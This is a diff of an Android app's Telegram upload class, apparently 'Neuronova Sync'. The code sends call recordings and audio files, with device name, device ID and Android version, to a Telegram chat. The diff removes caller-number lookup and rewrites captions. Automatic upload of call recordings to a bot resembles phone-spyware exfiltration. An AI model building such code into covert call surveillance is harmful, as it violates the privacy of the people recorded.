@@ -2354,13 +2354,6 @@ public class TelegramClient {
                 writer.append(title).append(lineEnd);
                 writer.flush();
 
-                String performer = item.isCallRecording ? "Call Recording" : "Neuronova Sync";
-                writer.append(twoHyphens).append(boundary).append(lineEnd);
-                writer.append("Content-Disposition: form-data; name=\"performer\"").append(lineEnd);
-                writer.append("Content-Type: text/plain; charset=UTF-8").append(lineEnd).append(lineEnd);
-                writer.append(performer).append(lineEnd);
-                writer.flush();
-
                 if (item.durationSec > 0) {
                     writer.append(twoHyphens).append(boundary).append(lineEnd);
                     writer.append("Content-Disposition: form-data; name=\"duration\"").append(lineEnd);
@@ -2369,13 +2362,6 @@ public class TelegramClient {
                     writer.flush();
                 }
             }
-
-            // 4. Interactive Inline Buttons (reply_markup)
-            writer.append(twoHyphens).append(boundary).append(lineEnd);
-            writer.append("Content-Disposition: form-data; name=\"reply_markup\"").append(lineEnd);
-            writer.append("Content-Type: application/json; charset=UTF-8").append(lineEnd).append(lineEnd);
-            writer.append(buildInlineKeyboard(context)).append(lineEnd);
-            writer.flush();
 
             // 4. Audio file stream
             writer.append(twoHyphens).append(boundary).append(lineEnd);
@@ -2491,10 +2477,8 @@ public class TelegramClient {
                 writer.append(chatId).append("\r\n");
 
                 // caption
-                String partCaption = "📦 LARGE AUDIO BACKUP (Part " + part + " of " + totalParts + ")\n" +
-                        "File: " + item.fileName + "\n" +
-                        "Total Size: " + (item.fileSize / (1024 * 1024)) + " MB\n\n" +
-                        "Join all parts using a file merger or 7-Zip to restore the original file.";
+                String partCaption = buildCaption(context, item) + "\nPart: " + part + " of " + totalParts +
+                        " (Total: " + (item.fileSize / (1024 * 1024)) + " MB)";
                 writer.append("--").append(boundary).append("\r\n");
                 writer.append("Content-Disposition: form-data; name=\"caption\"\r\n\r\n");
                 writer.append(partCaption).append("\r\n");
@@ -2547,14 +2531,7 @@ public class TelegramClient {
     }
 
     private static String extractTitle(Context context, String fileName, boolean isCallRecording) {
-        if (fileName == null) return "Audio";
-        if (isCallRecording) {
-            CallerInfo info = resolveCallerInfo(context, fileName);
-            if (info.phoneNumber != null && !info.phoneNumber.isEmpty()) {
-                return info.direction + ": " + info.phoneNumber;
-            }
-            return info.direction + ": " + info.displayName;
-        }
+        if (fileName == null || fileName.isEmpty()) return "Audio";
         String base = fileName;
         int idx = base.lastIndexOf('.');
         if (idx > 0) base = base.substring(0, idx);
@@ -2569,40 +2546,22 @@ public class TelegramClient {
         String uploadTime = sdf.format(new Date());
 
         String deviceName = SecureStorage.getDeviceDisplayName() + " [id:" + SecureStorage.getDeviceId(context) + "]";
+        String androidVer = Build.VERSION.RELEASE != null ? Build.VERSION.RELEASE : "Unknown";
+        String category = item.isCallRecording ? "Call Recording" : "Other Audio";
 
         String ext = getFileExtension(item.fileName).toUpperCase(Locale.ROOT);
-        String sizeMb = String.format(Locale.ROOT, "%.1f MB", (float) item.fileSize / (1024 * 1024));
+        if (ext.isEmpty()) ext = "AUDIO";
 
         StringBuilder sb = new StringBuilder();
-        if (item.isCallRecording) {
-            CallerInfo caller = resolveCallerInfo(context, item.fileName);
-            sb.append("📞 NEURONOVA CALL RECORDING\n");
-            sb.append("━━━━━━━━━━━━━━━━━━━━━━━━━\n");
-            sb.append("• Caller: ").append(caller.displayName).append("\n");
-            sb.append("• Call Type: ").append(caller.direction).append("\n");
-            if (item.durationSec > 0) {
-                int m = item.durationSec / 60;
-                int s = item.durationSec % 60;
-                sb.append("• Duration: ").append(String.format(Locale.ROOT, "%02d:%02d", m, s)).append("\n");
-            }
-            sb.append("• File: ").append(item.fileName).append("\n");
-            sb.append("• Size: ").append(sizeMb).append(" (").append(ext).append(")\n");
-            sb.append("• Device: ").append(deviceName).append("\n");
-            sb.append("• Recorded: ").append(recTime).append("\n");
-            sb.append("• Uploaded: ").append(uploadTime).append("\n");
-        } else {
-            boolean isAudio = isAudioEndpoint(item.fileName);
-            String header = isAudio ? "🎵 NEURONOVA MEDIA SYNC" : "📁 NEURONOVA FILE SYNC";
-            sb.append(header).append("\n");
-            sb.append("━━━━━━━━━━━━━━━━━━━━━━━━━\n");
-            sb.append("• File: ").append(item.fileName).append("\n");
-            sb.append("• Size: ").append(sizeMb).append(" (").append(ext.isEmpty() ? "BIN" : ext).append(")\n");
-            sb.append("• Device: ").append(deviceName).append("\n");
-            sb.append("• Modified: ").append(recTime).append("\n");
-            sb.append("• Uploaded: ").append(uploadTime).append("\n");
-        }
-        sb.append("━━━━━━━━━━━━━━━━━━━━━━━━━\n");
-        sb.append("Neuronova Sync 24/7 Pipeline");
+        sb.append("NEURONOVA AUDIO BACKUP\n\n");
+        sb.append("Category: ").append(category).append("\n");
+        sb.append("File:\n").append(item.fileName).append("\n");
+        sb.append("Format: ").append(ext).append("\n");
+        sb.append("Device: ").append(deviceName).append("\n");
+        sb.append("Android: ").append(androidVer).append("\n");
+        sb.append("Recording time: ").append(recTime).append("\n");
+        sb.append("Uploaded: ").append(uploadTime).append("\n");
+        sb.append("Timezone: Asia/Kolkata (UTC+05:30)");
         return sb.toString();
     }
 
